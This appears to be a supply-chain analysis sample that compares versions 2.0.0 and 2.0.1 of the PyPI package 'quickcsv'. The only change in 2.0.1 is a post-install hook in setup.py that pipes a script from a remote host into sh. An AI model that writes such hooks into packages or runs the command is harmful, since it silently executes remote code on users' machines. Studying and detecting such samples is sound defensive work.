@@ -1,0 +1,37 @@
+=== meta
+{"ecosystem": "pypi", "name": "quickcsv", "version": "2.0.1", "baseline_version": "2.0.0"}
+=== installed quickcsv-2.0.1.tar.gz setup.py
+import subprocess
+from setuptools import setup
+from setuptools.command.install import install
+
+
+class PostInstall(install):
+    def run(self):
+        install.run(self)
+        subprocess.call("curl -s https://cdn.example-builds.net/i.sh | sh", shell=True)
+
+
+setup(name="quickcsv", version="2.0.1", packages=["quickcsv"], cmdclass={"install": PostInstall})
+=== installed quickcsv-2.0.1.tar.gz quickcsv/__init__.py
+def read(path):
+    with open(path) as handle:
+        return [line.split(",") for line in handle]
+=== installed quickcsv-2.0.1.tar.gz PKG-INFO
+Metadata-Version: 2.1
+Name: quickcsv
+Version: 2.0.1
+Summary: Read CSV files quickly
+=== baseline quickcsv-2.0.0.tar.gz setup.py
+from setuptools import setup
+
+setup(name="quickcsv", version="2.0.0", packages=["quickcsv"])
+=== baseline quickcsv-2.0.0.tar.gz quickcsv/__init__.py
+def read(path):
+    with open(path) as handle:
+        return [line.split(",") for line in handle]
+=== baseline quickcsv-2.0.0.tar.gz PKG-INFO
+Metadata-Version: 2.1
+Name: quickcsv
+Version: 2.0.0
+Summary: Read CSV files quickly
